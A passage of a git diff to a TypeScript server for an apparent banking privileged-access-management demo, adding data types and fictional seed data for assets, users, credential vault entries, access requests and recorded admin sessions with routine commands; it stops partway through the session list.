@@ -12,45 +12,540 @@ const PORT = Number(process.env.PORT || process.env.SERVER_PORT || 3000);
 const HOST = '0.0.0.0';
 const FRONTEND_ROOT = path.resolve(__dirname, 'frontend');
 const FRONTEND_DIST = path.resolve(FRONTEND_ROOT, 'dist');
+const PUBLIC_ROOT = path.resolve(__dirname, 'public');
 const IS_PROD = process.env.NODE_ENV === 'production';
 
-// Allowed protocols matching AssetController.java and V1__pam_core.sql
 const ALLOWED_PROTOCOLS = new Set([
   'SSH',
   'RDP',
   'HTTPS',
+  'ORACLE',
   'POSTGRES',
   'MYSQL',
   'KUBERNETES',
+  'POWERSHELL',
+  'NETWORK_CLI',
+  'SWIFT',
 ]);
 
 type Asset = {
   id: string;
   name: string;
   hostname: string;
+  ip: string;
+  category:
+    | 'Core Banking'
+    | 'Digital Banking'
+    | 'Payment Systems'
+    | 'SWIFT'
+    | 'Database'
+    | 'Application'
+    | 'Infrastructure'
+    | 'Network'
+    | 'Security'
+    | 'Identity'
+    | 'Container'
+    | 'Third-Party';
   protocol: string;
-  environment: string;
-  criticality: string;
+  environment: 'PROD' | 'UAT' | 'DR';
+  criticality: 'CRITICAL' | 'HIGH' | 'MEDIUM' | 'LOW';
+  ownerTeam: string;
+  osVersion: string;
+  compliance: 'Compliant' | 'Attention' | 'Non-Compliant';
+  eolStatus: 'Supported' | 'EOSL Soon' | 'Unsupported';
+  privilegedAccounts: number;
+  lastScanned: string;
+};
+
+type PamUser = {
+  id: string;
+  username: string;
+  fullName: string;
+  email: string;
+  department: string;
+  branch: string;
+  roles: string[];
+  source: 'AD / LDAPS' | 'Keycloak SSO' | 'Local Break-Glass' | 'Vendor IdP';
+  mfaMethod: 'WebAuthn' | 'TOTP' | 'FIDO2 + TOTP' | 'Bypass Risk';
+  status: 'Active' | 'Dormant' | 'Disabled' | 'Temporary';
+  riskScore: number;
+  lastLogin: string;
+  createdAt: string;
+  recertified: boolean;
+};
+
+type VaultItem = {
+  id: string;
+  vaultName: string;
+  accountName: string;
+  targetHost: string;
+  secretRef: string;
+  credentialType: 'Password' | 'SSH Key' | 'DB Service' | 'API Token' | 'Network Secret' | 'Dynamic Lease';
+  owner: string;
+  rotationPolicy: string;
+  lastRotated: string;
+  nextRotation: string;
+  rotationStatus: 'Compliant' | 'Due Soon' | 'Failed';
+  checkedOutBy: string | null;
+  checkoutExpires: string | null;
+  accessCount30d: number;
+  exposureDetected: boolean;
 };
 
 type RequestRecord = {
   id: string;
   assetId: string;
+  assetName: string;
   requester: string;
+  department: string;
   justification: string;
   ticketReference: string;
   requestedMinutes: number;
-  accessLevel: string;
-  status: 'PENDING' | 'APPROVED' | 'REJECTED';
+  accessLevel: 'READ_ONLY' | 'STANDARD_ADMIN' | 'ELEVATED_ROOT' | 'BREAK_GLASS';
+  approvalChain: string;
+  riskLevel: 'LOW' | 'MEDIUM' | 'HIGH' | 'CRITICAL';
+  status: 'PENDING' | 'APPROVED' | 'REJECTED' | 'REVOKED' | 'EXPIRED';
   approver: string | null;
+  comment: string | null;
+  isBreakGlass: boolean;
+  slaRemainingMins: number;
   createdAt: string;
   expiresAt: string | null;
 };
 
-// In-memory stores (replacing ConcurrentHashMap in Java controllers; no DB connected in preview)
-const assets = new Map<string, Asset>();
-const accessRequests = new Map<string, RequestRecord>();
+type SessionCommand = {
+  offsetSec: number;
+  timestamp: string;
+  command: string;
+  output: string;
+  flagged: boolean;
+  flagReason?: string;
+};
 
+type RecordedSession = {
+  id: string;
+  user: string;
+  role: string;
+  target: string;
+  assetCategory: string;
+  protocol: string;
+  sourceIp: string;
+  gatewayNode: string;
+  status: 'Live' | 'Recorded' | 'Terminated' | 'Flagged';
+  riskLevel: 'LOW' | 'MEDIUM' | 'HIGH' | 'CRITICAL';
+  startedAt: string;
+  durationSec: number;
+  recordingHash: string;
+  recordingStore: string;
+  watermarked: boolean;
+  fileTransfers: number;
+  clipboardEvents: number;
+  ticketRef: string;
+  commands: SessionCommand[];
+};
+
+type AuditEvent = {
+  id: number;
+  eventId: string;
+  actor: string;
+  eventType: string;
+  resourceType: string;
+  resourceId: string;
+  framework: string;
+  summary: string;
+  previousHash: string;
+  eventHash: string;
+  createdAt: string;
+};
+
+type RiskBehaviorRecord = {
+  id: string;
+  timeUtc: string;
+  user: string;
+  department: string;
+  role: string;
+  eventName: string;
+  resource: string;
+  category: 'CBS' | 'SWIFT' | 'DB' | 'Network' | 'IAM' | 'Cloud';
+  flags: {
+    impossibleTravel: number;
+    unusualIsp: number;
+    unusualTime: number;
+    rareAction: number;
+    privEscalation: number;
+    newDevice: number;
+    burstActivity: number;
+  };
+  anomalyScore: number;
+  severity: 'CRITICAL' | 'HIGH' | 'MEDIUM' | 'LOW';
+  reasons: string[];
+  sourceIp: string;
+  isp: string;
+  device: string;
+  disposition: 'OPEN' | 'INVESTIGATING' | 'MITIGATED';
+};
+
+type VendorAccess = {
+  id: string;
+  vendorOrg: string;
+  contactName: string;
+  email: string;
+  sponsor: string;
+  contractRef: string;
+  allowedIps: string[];
+  targetSystems: string[];
+  supportWindow: string;
+  mfaEnforced: boolean;
+  recordingEnforced: boolean;
+  fileTransferBlocked: boolean;
+  expiresAt: string;
+  status: 'Active' | 'Pending' | 'Expired' | 'Revoked';
+};
+
+type DatabaseActivity = {
+  id: string;
+  timestamp: string;
+  dbaUser: string;
+  dbName: string;
+  engine: 'Oracle' | 'MySQL' | 'PostgreSQL';
+  statementType: 'SELECT' | 'DDL' | 'DML' | 'EXPORT' | 'GRANT' | 'PROC';
+  targetObject: string;
+  rowsAffected: number;
+  sensitiveTable: boolean;
+  ticketRef: string;
+  status: 'Allowed' | 'Flagged' | 'Blocked';
+  snippet: string;
+};
+
+type NetworkChange = {
+  id: string;
+  device: string;
+  vendor: 'FortiGate' | 'FortiWeb' | 'Cisco' | 'IPS/IDS';
+  operator: string;
+  changeSummary: string;
+  ticketRef: string;
+  approvalStatus: 'Approved' | 'Pending' | 'Unauthorized';
+  backupHash: string;
+  diffPreview: string;
+  timestamp: string;
+};
+
+type GatewayNode = {
+  id: string;
+  name: string;
+  region: string;
+  protocols: string[];
+  activeSessions: number;
+  maxSessions: number;
+  cpuPct: number;
+  memPct: number;
+  latencyMs: number;
+  status: 'Healthy' | 'Degraded' | 'Failover';
+  certExpiresDays: number;
+  nlaEnforced: boolean;
+  recordingReady: boolean;
+};
+
+type SiemConnector = {
+  id: string;
+  name: string;
+  category: string;
+  endpoint: string;
+  status: 'Connected' | 'Degraded' | 'Pending';
+  events24h: number;
+  lastSync: string;
+  description: string;
+};
+
+type ContainmentAction = {
+  id: string;
+  action: string;
+  target: string;
+  operator: string;
+  incidentRef: string;
+  status: 'Completed' | 'Awaiting Approval';
+  timestamp: string;
+};
+
+function sha256(input: string): string {
+  return crypto.createHash('sha256').update(input).digest('hex');
+}
+
+function nowIso(offsetMs = 0): string {
+  return new Date(Date.now() + offsetMs).toISOString();
+}
+
+// ==========================================
+// In-Memory Enterprise Banking PAM Seed Data
+// ==========================================
+const assets = new Map<string, Asset>();
+const initialAssets: Asset[] = [
+  { id: 'ast-cbs-01', name: 'T24 Core Banking App', hostname: 'cbs-app-prd-01.bank.local', ip: '10.10.20.11', category: 'Core Banking', protocol: 'SSH', environment: 'PROD', criticality: 'CRITICAL', ownerTeam: 'Core Banking Ops', osVersion: 'RHEL 9.4', compliance: 'Compliant', eolStatus: 'Supported', privilegedAccounts: 8, lastScanned: '12m ago' },
+  { id: 'ast-cbs-02', name: 'CBS Primary Oracle RAC', hostname: 'cbs-ora-prd-01.bank.local', ip: '10.10.24.10', category: 'Database', protocol: 'ORACLE', environment: 'PROD', criticality: 'CRITICAL', ownerTeam: 'Database Platform', osVersion: 'Oracle 19c / OL8', compliance: 'Compliant', eolStatus: 'Supported', privilegedAccounts: 6, lastScanned: '8m ago' },
+  { id: 'ast-swf-01', name: 'SWIFT Alliance Access', hostname: 'swf-aa-prd-01.swift.local', ip: '10.90.4.15', category: 'SWIFT', protocol: 'SWIFT', environment: 'PROD', criticality: 'CRITICAL', ownerTeam: 'SWIFT Operations', osVersion: 'RHEL 8.10', compliance: 'Compliant', eolStatus: 'Supported', privilegedAccounts: 4, lastScanned: '4m ago' },
+  { id: 'ast-swf-02', name: 'SWIFT Interface Gateway', hostname: 'swf-gw-prd-02.swift.local', ip: '10.90.4.16', category: 'SWIFT', protocol: 'HTTPS', environment: 'PROD', criticality: 'CRITICAL', ownerTeam: 'SWIFT Operations', osVersion: 'Hardened Appliance', compliance: 'Compliant', eolStatus: 'Supported', privilegedAccounts: 3, lastScanned: '6m ago' },
+  { id: 'ast-dig-01', name: 'Internet Banking Portal', hostname: 'ib-web-prd-01.dmz.local', ip: '10.20.15.22', category: 'Digital Banking', protocol: 'HTTPS', environment: 'PROD', criticality: 'HIGH', ownerTeam: 'Digital Channels', osVersion: 'Ubuntu 22.04 LTS', compliance: 'Compliant', eolStatus: 'Supported', privilegedAccounts: 5, lastScanned: '18m ago' },
+  { id: 'ast-dig-02', name: 'Mobile & USSD API Node', hostname: 'mob-api-prd-03.bank.local', ip: '10.20.16.40', category: 'Digital Banking', protocol: 'KUBERNETES', environment: 'PROD', criticality: 'HIGH', ownerTeam: 'Digital Channels', osVersion: 'EKS/K8s 1.31', compliance: 'Compliant', eolStatus: 'Supported', privilegedAccounts: 7, lastScanned: '22m ago' },
+  { id: 'ast-pay-01', name: 'National Payment Switch', hostname: 'pay-sw-prd-01.bank.local', ip: '10.30.8.12', category: 'Payment Systems', protocol: 'SSH', environment: 'PROD', criticality: 'CRITICAL', ownerTeam: 'Payments Engineering', osVersion: 'RHEL 9.3', compliance: 'Attention', eolStatus: 'Supported', privilegedAccounts: 5, lastScanned: '9m ago' },
+  { id: 'ast-db-02', name: 'Digital Wallet MySQL', hostname: 'wlt-mysql-prd-01.bank.local', ip: '10.24.11.50', category: 'Database', protocol: 'MYSQL', environment: 'PROD', criticality: 'HIGH', ownerTeam: 'Database Platform', osVersion: 'MySQL 8.0.38', compliance: 'Compliant', eolStatus: 'Supported', privilegedAccounts: 4, lastScanned: '15m ago' },
+  { id: 'ast-db-03', name: 'Analytics PostgreSQL HA', hostname: 'bi-pg-prd-01.bank.local', ip: '10.24.14.21', category: 'Database', protocol: 'POSTGRES', environment: 'PROD', criticality: 'HIGH', ownerTeam: 'Data Engineering', osVersion: 'PostgreSQL 16.4', compliance: 'Compliant', eolStatus: 'Supported', privilegedAccounts: 5, lastScanned: '27m ago' },
+  { id: 'ast-app-01', name: 'Middleware Tomcat Cluster', hostname: 'mw-tom-prd-04.bank.local', ip: '10.12.33.14', category: 'Application', protocol: 'SSH', environment: 'PROD', criticality: 'HIGH', ownerTeam: 'Middleware Team', osVersion: 'WildFly / RHEL 8.9', compliance: 'Attention', eolStatus: 'Supported', privilegedAccounts: 6, lastScanned: '30m ago' },
+  { id: 'ast-inf-01', name: 'HQ Windows Bastion Host', hostname: 'win-mgmt-01.ad.bank.local', ip: '10.40.2.10', category: 'Infrastructure', protocol: 'RDP', environment: 'PROD', criticality: 'HIGH', ownerTeam: 'Infra Operations', osVersion: 'Windows Server 2022', compliance: 'Compliant', eolStatus: 'Supported', privilegedAccounts: 9, lastScanned: '11m ago' },
+  { id: 'ast-net-01', name: 'Core Cisco Nexus 9K', hostname: 'core-nx9k-01.net.local', ip: '10.50.1.1', category: 'Network', protocol: 'NETWORK_CLI', environment: 'PROD', criticality: 'CRITICAL', ownerTeam: 'Network Engineering', osVersion: 'NX-OS 10.3', compliance: 'Compliant', eolStatus: 'Supported', privilegedAccounts: 4, lastScanned: '5m ago' },
+  { id: 'ast-sec-01', name: 'DC FortiGate Perimeter FW', hostname: 'fg-dc-prd-01.sec.local', ip: '10.50.10.2', category: 'Security', protocol: 'HTTPS', environment: 'PROD', criticality: 'CRITICAL', ownerTeam: 'IS Security', osVersion: 'FortiOS 7.4.4', compliance: 'Compliant', eolStatus: 'Supported', privilegedAccounts: 3, lastScanned: '3m ago' },
+  { id: 'ast-sec-02', name: 'FortiWeb WAF Cluster', hostname: 'fw-waf-prd-01.sec.local', ip: '10.50.12.8', category: 'Security', protocol: 'HTTPS', environment: 'PROD', criticality: 'HIGH', ownerTeam: 'IS Security', osVersion: 'FortiWeb 7.4', compliance: 'Compliant', eolStatus: 'Supported', privilegedAccounts: 3, lastScanned: '14m ago' },
+  { id: 'ast-id-01', name: 'Active Directory DC-01', hostname: 'ad-dc01.bank.local', ip: '10.40.1.5', category: 'Identity', protocol: 'POWERSHELL', environment: 'PROD', criticality: 'CRITICAL', ownerTeam: 'Identity Team', osVersion: 'Windows Server 2022', compliance: 'Compliant', eolStatus: 'Supported', privilegedAccounts: 5, lastScanned: '7m ago' },
+  { id: 'ast-id-02', name: 'Keycloak SSO Cluster', hostname: 'sso-kc-prd.bank.local', ip: '10.40.5.12', category: 'Identity', protocol: 'HTTPS', environment: 'PROD', criticality: 'CRITICAL', ownerTeam: 'Identity Team', osVersion: 'Keycloak 26 / RHEL 9', compliance: 'Compliant', eolStatus: 'Supported', privilegedAccounts: 3, lastScanned: '9m ago' },
+  { id: 'ast-cnt-01', name: 'Payment OpenShift Cluster', hostname: 'ocp-pay-prd.bank.local', ip: '10.60.1.10', category: 'Container', protocol: 'KUBERNETES', environment: 'PROD', criticality: 'HIGH', ownerTeam: 'Platform Engineering', osVersion: 'OCP 4.16', compliance: 'Compliant', eolStatus: 'Supported', privilegedAccounts: 6, lastScanned: '20m ago' },
+  { id: 'ast-3p-01', name: 'Partner API Gateway', hostname: 'api-partner-prd.dmz.local', ip: '10.70.4.25', category: 'Third-Party', protocol: 'HTTPS', environment: 'PROD', criticality: 'HIGH', ownerTeam: 'Integration Team', osVersion: 'CentOS 7.9 (Legacy)', compliance: 'Non-Compliant', eolStatus: 'Unsupported', privilegedAccounts: 4, lastScanned: '17m ago' },
+  { id: 'ast-uat-01', name: 'CBS UAT Database', hostname: 'cbs-ora-uat-01.bank.local', ip: '10.110.24.10', category: 'Database', protocol: 'ORACLE', environment: 'UAT', criticality: 'MEDIUM', ownerTeam: 'Database Platform', osVersion: 'Oracle 19c / OL8', compliance: 'Compliant', eolStatus: 'Supported', privilegedAccounts: 5, lastScanned: '42m ago' },
+  { id: 'ast-dr-01', name: 'DR Vault Standby Node', hostname: 'vault-dr-02.dr.local', ip: '10.200.5.10', category: 'Infrastructure', protocol: 'SSH', environment: 'DR', criticality: 'CRITICAL', ownerTeam: 'PAM Operations', osVersion: 'RHEL 9.4', compliance: 'Compliant', eolStatus: 'Supported', privilegedAccounts: 2, lastScanned: '10m ago' },
+];
+initialAssets.forEach((a) => assets.set(a.id, a));
+
+const users = new Map<string, PamUser>();
+const initialUsers: PamUser[] = [
+  { id: 'usr-1', username: 'abebe.cbs', fullName: 'Abebe Tadesse', email: 'abebe.tadesse@bank.local', department: 'Core Banking', branch: 'HQ — Addis Ababa', roles: ['CBS Administrator', 'Access Requester'], source: 'AD / LDAPS', mfaMethod: 'WebAuthn', status: 'Active', riskScore: 22, lastLogin: '14m ago', createdAt: '2025-03-11', recertified: true },
+  { id: 'usr-2', username: 'sara.approver', fullName: 'Sara Mekonnen', email: 'sara.mekonnen@bank.local', department: 'Information Security', branch: 'HQ — Addis Ababa', roles: ['IS Security Officer', 'Access Approver'], source: 'Keycloak SSO', mfaMethod: 'FIDO2 + TOTP', status: 'Active', riskScore: 8, lastLogin: '6m ago', createdAt: '2024-09-02', recertified: true },
+  { id: 'usr-3', username: 'dawit.dba', fullName: 'Dawit Bekele', email: 'dawit.bekele@bank.local', department: 'Database Platform', branch: 'HQ — Addis Ababa', roles: ['Database Administrator', 'Access Requester'], source: 'AD / LDAPS', mfaMethod: 'TOTP', status: 'Active', riskScore: 76, lastLogin: '3m ago', createdAt: '2024-11-19', recertified: true },
+  { id: 'usr-4', username: 'hiwot.swift', fullName: 'Hiwot Alemayehu', email: 'hiwot.alemayehu@bank.local', department: 'SWIFT Operations', branch: 'HQ — Treasury Floor', roles: ['SWIFT Security Officer', 'Access Approver'], source: 'Keycloak SSO', mfaMethod: 'FIDO2 + TOTP', status: 'Active', riskScore: 14, lastLogin: '25m ago', createdAt: '2024-04-15', recertified: true },
+  { id: 'usr-5', username: 'yohannes.net', fullName: 'Yohannes Girma', email: 'yohannes.girma@bank.local', department: 'Network & Security', branch: 'HQ Data Center', roles: ['Network Administrator', 'System Administrator'], source: 'AD / LDAPS', mfaMethod: 'WebAuthn', status: 'Active', riskScore: 48, lastLogin: '41m ago', createdAt: '2025-01-22', recertified: true },
+  { id: 'usr-6', username: 'tigist.audit', fullName: 'Tigist Hailu', email: 'tigist.hailu@bank.local', department: 'Internal Audit', branch: 'HQ — Compliance', roles: ['Internal Auditor'], source: 'Keycloak SSO', mfaMethod: 'TOTP', status: 'Active', riskScore: 4, lastLogin: '1h ago', createdAt: '2024-06-30', recertified: true },
+  { id: 'usr-7', username: 'mulu.soc', fullName: 'Mulugeta Kebede', email: 'mulugeta.k@bank.local', department: 'SOC', branch: 'HQ — Cyber Defense', roles: ['SOC Analyst', 'PAM Security Administrator'], source: 'Keycloak SSO', mfaMethod: 'FIDO2 + TOTP', status: 'Active', riskScore: 11, lastLogin: '2m ago', createdAt: '2025-02-14', recertified: true },
+  { id: 'usr-8', username: 'solomon.legacy', fullName: 'Solomon Tesfaye', email: 'solomon.t@bank.local', department: 'Branch IT', branch: 'Dire Dawa Regional', roles: ['System Administrator'], source: 'AD / LDAPS', mfaMethod: 'Bypass Risk', status: 'Dormant', riskScore: 84, lastLogin: '97d ago', createdAt: '2023-05-08', recertified: false },
+  { id: 'usr-9', username: 'vnd.temenos01', fullName: 'Marco Rossi (Temenos)', email: 'm.rossi@temenos-support.example', department: 'External Vendor', branch: 'Remote Vendor Zone', roles: ['Vendor Administrator'], source: 'Vendor IdP', mfaMethod: 'TOTP', status: 'Temporary', riskScore: 54, lastLogin: '2h ago', createdAt: '2026-12-12', recertified: true },
+  { id: 'usr-10', username: 'breakglass.01', fullName: 'Emergency Break-Glass 01', email: 'bg01@pam.bank.local', department: 'PAM Governance', branch: 'Sealed Vault Safe', roles: ['PAM Super Administrator'], source: 'Local Break-Glass', mfaMethod: 'FIDO2 + TOTP', status: 'Disabled', riskScore: 18, lastLogin: '184d ago', createdAt: '2024-01-01', recertified: true },
+];
+initialUsers.forEach((u) => users.set(u.id, u));
+
+const vaultItems = new Map<string, VaultItem>();
+const initialVaultItems: VaultItem[] = [
+  { id: 'vlt-1', vaultName: '_GlobalPA', accountName: 'cbs_app_sudo', targetHost: 'cbs-app-prd-01.bank.local', secretRef: 'vault://cbs-prod/linux/cbs_app_sudo#v28', credentialType: 'SSH Key', owner: 'Core Banking Ops', rotationPolicy: '30d Auto-Rotate', lastRotated: '12d ago', nextRotation: 'in 18d', rotationStatus: 'Compliant', checkedOutBy: 'abebe.cbs', checkoutExpires: 'in 42m', accessCount30d: 19, exposureDetected: false },
+  { id: 'vlt-2', vaultName: '_GlobalPA', accountName: 'ora_sysdba_prd', targetHost: 'cbs-ora-prd-01.bank.local', secretRef: 'vault://cbs-prod/oracle/sysdba#v41', credentialType: 'DB Service', owner: 'Database Platform', rotationPolicy: '14d Auto-Rotate', lastRotated: '11d ago', nextRotation: 'in 3d', rotationStatus: 'Due Soon', checkedOutBy: 'dawit.dba', checkoutExpires: 'in 19m', accessCount30d: 14, exposureDetected: false },
+  { id: 'vlt-3', vaultName: 'SWIFT_Zone', accountName: 'swf_alliance_ops', targetHost: 'swf-aa-prd-01.swift.local', secretRef: 'vault://swift-isolated/aa/ops#v19', credentialType: 'Password', owner: 'SWIFT Operations', rotationPolicy: '7d Dual-Custody', lastRotated: '3d ago', nextRotation: 'in 4d', rotationStatus: 'Compliant', checkedOutBy: null, checkoutExpires: null, accessCount30d: 6, exposureDetected: false },
+  { id: 'vlt-4', vaultName: 'SWIFT_Zone', accountName: 'swf_key_custodian', targetHost: 'swf-gw-prd-02.swift.local', secretRef: 'vault://swift-isolated/hsm/custodian#v09', credentialType: 'API Token', owner: 'SWIFT Operations', rotationPolicy: '30d Hardware-Backed', lastRotated: '16d ago', nextRotation: 'in 14d', rotationStatus: 'Compliant', checkedOutBy: null, checkoutExpires: null, accessCount30d: 3, exposureDetected: false },
+  { id: 'vlt-5', vaultName: 'Network_Sec', accountName: 'fg_super_admin', targetHost: 'fg-dc-prd-01.sec.local', secretRef: 'vault://net-sec/fortigate/super#v22', credentialType: 'Network Secret', owner: 'IS Security', rotationPolicy: '14d Auto-Rotate', lastRotated: '18d ago', nextRotation: 'Overdue 4d', rotationStatus: 'Failed', checkedOutBy: null, checkoutExpires: null, accessCount30d: 11, exposureDetected: true },
+  { id: 'vlt-6', vaultName: 'Network_Sec', accountName: 'nx9k_enable_adm', targetHost: 'core-nx9k-01.net.local', secretRef: 'vault://net-sec/cisco/nx9k#v17', credentialType: 'Network Secret', owner: 'Network Engineering', rotationPolicy: '30d Auto-Rotate', lastRotated: '6d ago', nextRotation: 'in 24d', rotationStatus: 'Compliant', checkedOutBy: 'yohannes.net', checkoutExpires: 'in 55m', accessCount30d: 8, exposureDetected: false },
+  { id: 'vlt-7', vaultName: 'Databases', accountName: 'mysql_wlt_mgr', targetHost: 'wlt-mysql-prd-01.bank.local', secretRef: 'vault://db/mysql/wlt_mgr#v31', credentialType: 'Dynamic Lease', owner: 'Database Platform', rotationPolicy: '2h Ephemeral Lease', lastRotated: '1h ago', nextRotation: 'in 1h', rotationStatus: 'Compliant', checkedOutBy: null, checkoutExpires: null, accessCount30d: 27, exposureDetected: false },
+  { id: 'vlt-8', vaultName: 'Databases', accountName: 'pg_bi_admin', targetHost: 'bi-pg-prd-01.bank.local', secretRef: 'vault://db/postgres/bi_admin#v15', credentialType: 'Dynamic Lease', owner: 'Data Engineering', rotationPolicy: '4h Ephemeral Lease', lastRotated: '2h ago', nextRotation: 'in 2h', rotationStatus: 'Compliant', checkedOutBy: null, checkoutExpires: null, accessCount30d: 34, exposureDetected: false },
+  { id: 'vlt-9', vaultName: '_Admin accounts', accountName: 'ad_tier0_admin', targetHost: 'ad-dc01.bank.local', secretRef: 'vault://identity/ad/tier0#v52', credentialType: 'Password', owner: 'Identity Team', rotationPolicy: '7d Auto-Rotate', lastRotated: '2d ago', nextRotation: 'in 5d', rotationStatus: 'Compliant', checkedOutBy: null, checkoutExpires: null, accessCount30d: 5, exposureDetected: false },
+  { id: 'vlt-10', vaultName: 'Vendor_Safe', accountName: 'vnd_temenos_ssh', targetHost: 'mw-tom-prd-04.bank.local', secretRef: 'vault://vendor/temenos/tomcat#v04', credentialType: 'SSH Key', owner: 'Integration Team', rotationPolicy: 'Per-Session Rotate', lastRotated: '2h ago', nextRotation: 'On Checkout End', rotationStatus: 'Compliant', checkedOutBy: 'vnd.temenos01', checkoutExpires: 'in 30m', accessCount30d: 4, exposureDetected: false },
+];
+initialVaultItems.forEach((v) => vaultItems.set(v.id, v));
+
+const accessRequests = new Map<string, RequestRecord>();
+const initialRequests: RequestRecord[] = [
+  { id: 'req-101', assetId: 'ast-swf-01', assetName: 'SWIFT Alliance Access', requester: 'abebe.cbs', department: 'Core Banking', justification: 'Investigate delayed MT103 acknowledgement queue', ticketReference: 'CHG-2026-4410', requestedMinutes: 45, accessLevel: 'ELEVATED_ROOT', approvalChain: 'SWIFT Security Officer + IS Security', riskLevel: 'CRITICAL', status: 'PENDING', approver: null, comment: null, isBreakGlass: false, slaRemainingMins: 14, createdAt: nowIso(-16 * 60_000), expiresAt: null },
+  { id: 'req-102', assetId: 'ast-sec-01', assetName: 'DC FortiGate Perimeter FW', requester: 'yohannes.net', department: 'Network & Security', justification: 'Add IPS allowlist for DR replication subnet', ticketReference: 'CHG-2026-4418', requestedMinutes: 60, accessLevel: 'STANDARD_ADMIN', approvalChain: 'IS Security + Network Lead', riskLevel: 'HIGH', status: 'PENDING', approver: null, comment: null, isBreakGlass: false, slaRemainingMins: 28, createdAt: nowIso(-11 * 60_000), expiresAt: null },
+  { id: 'req-103', assetId: 'ast-cbs-02', assetName: 'CBS Primary Oracle RAC', requester: 'dawit.dba', department: 'Database Platform', justification: 'Emergency tablespace resize during EOD batch', ticketReference: 'INC-2026-9821', requestedMinutes: 30, accessLevel: 'BREAK_GLASS', approvalChain: 'IS Security + Head of IT Ops', riskLevel: 'CRITICAL', status: 'PENDING', approver: null, comment: null, isBreakGlass: true, slaRemainingMins: 6, createdAt: nowIso(-5 * 60_000), expiresAt: null },
+  { id: 'req-104', assetId: 'ast-cbs-01', assetName: 'T24 Core Banking App', requester: 'abebe.cbs', department: 'Core Banking', justification: 'Restart COB worker service on node 01', ticketReference: 'CHG-2026-4399', requestedMinutes: 90, accessLevel: 'STANDARD_ADMIN', approvalChain: 'System Owner + IS Security', riskLevel: 'HIGH', status: 'APPROVED', approver: 'sara.approver', comment: 'Approved within maintenance window.', isBreakGlass: false, slaRemainingMins: 0, createdAt: nowIso(-50 * 60_000), expiresAt: nowIso(40 * 60_000) },
+  { id: 'req-105', assetId: 'ast-app-01', assetName: 'Middleware Tomcat Cluster', requester: 'vnd.temenos01', department: 'External Vendor', justification: 'Apply hotfix patch for ISO 20022 parser', ticketReference: 'VND-2026-119', requestedMinutes: 60, accessLevel: 'STANDARD_ADMIN', approvalChain: 'Business Sponsor + IS Security', riskLevel: 'HIGH', status: 'APPROVED', approver: 'sara.approver', comment: 'IP allowlisted, recording mandatory.', isBreakGlass: false, slaRemainingMins: 0, createdAt: nowIso(-35 * 60_000), expiresAt: nowIso(25 * 60_000) },
+  { id: 'req-106', assetId: 'ast-uat-01', assetName: 'CBS UAT Database', requester: 'dawit.dba', department: 'Database Platform', justification: 'Validate quarterly index rebuild script', ticketReference: 'REQ-2026-7721', requestedMinutes: 120, accessLevel: 'READ_ONLY', approvalChain: 'Database Lead', riskLevel: 'LOW', status: 'APPROVED', approver: 'sara.approver', comment: 'Routine UAT validation.', isBreakGlass: false, slaRemainingMins: 0, createdAt: nowIso(-180 * 60_000), expiresAt: nowIso(-60 * 60_000) },
+  { id: 'req-107', assetId: 'ast-id-01', assetName: 'Active Directory DC-01', requester: 'solomon.legacy', department: 'Branch IT', justification: 'Unlock regional branch printer GPO', ticketReference: 'INC-2026-9701', requestedMinutes: 60, accessLevel: 'ELEVATED_ROOT', approvalChain: 'Identity Owner + IS Security', riskLevel: 'HIGH', status: 'REJECTED', approver: 'sara.approver', comment: 'Dormant account with MFA bypass risk. Recertify first.', isBreakGlass: false, slaRemainingMins: 0, createdAt: nowIso(-260 * 60_000), expiresAt: null },
+];
+initialRequests.forEach((r) => accessRequests.set(r.id, r));
+
+const sessions = new Map<string, RecordedSession>();
+const initialSessions: RecordedSession[] = [
+  {
+    id: 'ses-9041',
+    user: 'abebe.cbs',
+    role: 'CBS Administrator',
+    target: 'cbs-app-prd-01.bank.local',
+    assetCategory: 'Core Banking',
+    protocol: 'SSH',
+    sourceIp: '10.8.176.19',
+    gatewayNode: 'gw-dc1-01',
+    status: 'Live',
+    riskLevel: 'LOW',
+    startedAt: '2026-12-31 22:12:04',
+    durationSec: 47,
+    recordingHash: '9f84a2c1e0b7d6543281a6f3d4b8c1e7f2a0b5c8d3e4f9a1b2c3d4e5f6a7b8c9',
+    recordingStore: 'worm://pam-recordings/2026/12/ses-9041.cast',
+    watermarked: true,
+    fileTransfers: 0,
+    clipboardEvents: 1,
+    ticketRef: 'CHG-2026-4399',
+    commands: [
+      { offsetSec: 2, timestamp: '22:12:06', command: 'whoami', output: 'cbs_app_sudo', flagged: false },
+      { offsetSec: 8, timestamp: '22:12:12', command: 'systemctl status t24-cob.service', output: '● t24-cob.service - Temenos T24 COB Worker\n   Active: active (running) since Thu 2026-12-31 19:00:11 EAT\n   Main PID: 14281 (java)\n   Memory: 12.4G (max: 24.0G)', flagged: false },
+      { offsetSec: 17, timestamp: '22:12:21', command: 'df -h /opt/t24 /var/log', output: 'Filesystem      Size  Used Avail Use% Mounted on\n/dev/nvme0n1p1  500G  184G  316G  37% /opt/t24\n/dev/nvme0n2p1  100G   29G   71G  29% /var/log', flagged: false },
+      { offsetSec: 28, timestamp: '22:12:32', command: 'tail -n 6 /var/log/t24/cob.log', output: '[INFO] Batch stage A04 completed in 14.2s\n[INFO] Posting queue healthy (depth=18)\n[INFO] Reconciliation checksum verified', flagged: false },
+      { offsetSec: 39, timestamp: '22:12:43', command: 'cat /etc/bank-pam/session.notice', output: 'All privileged keystrokes are recorded and hashed to WORM storage.\nTicket CHG-2026-4399 verified.', flagged: false },
+    ],
+  },
+  {
+    id: 'ses-9040',
+    user: 'dawit.dba',
+    role: 'Database Administrator',
+    target: 'cbs-ora-prd-01.bank.local',
+    assetCategory: 'Database',
+    protocol: 'ORACLE',
+    sourceIp: '10.8.198.44',
+    gatewayNode: 'gw-dc1-02',
+    status: 'Flagged',
+    riskLevel: 'HIGH',
+    startedAt: '2026-12-31 21:54:18',
+    durationSec: 52,
+    recordingHash: '3d71f9b0c2e4a815623f1c7e9d0b4a2f8c6e1d3b5a7f9c0e2d4b6a8f1c3e5d7a',
+    recordingStore: 'worm://pam-recordings/2026/12/ses-9040.dbrec',
+    watermarked: true,
+    fileTransfers: 1,
+    clipboardEvents: 4,
+    ticketRef: 'INC-2026-9821',
+    commands: [
+      { offsetSec: 3, timestamp: '21:54:21', command: 'SELECT instance_name, status FROM v$instance;', output: 'INSTANCE_NAME    STATUS\n---------------- ------------\nCBSPRD1          OPEN', flagged: false },
+      { offsetSec: 12, timestamp: '21:54:30', command: 'SELECT tablespace_name, used_percent FROM dba_tablespace_usage_metrics;', output: 'TABLESPACE_NAME  USED_PERCENT\n---------------- ------------\nCBS_TXN_DATA     94.8\nCBS_AUDIT_IDX    61.2', flagged: false },
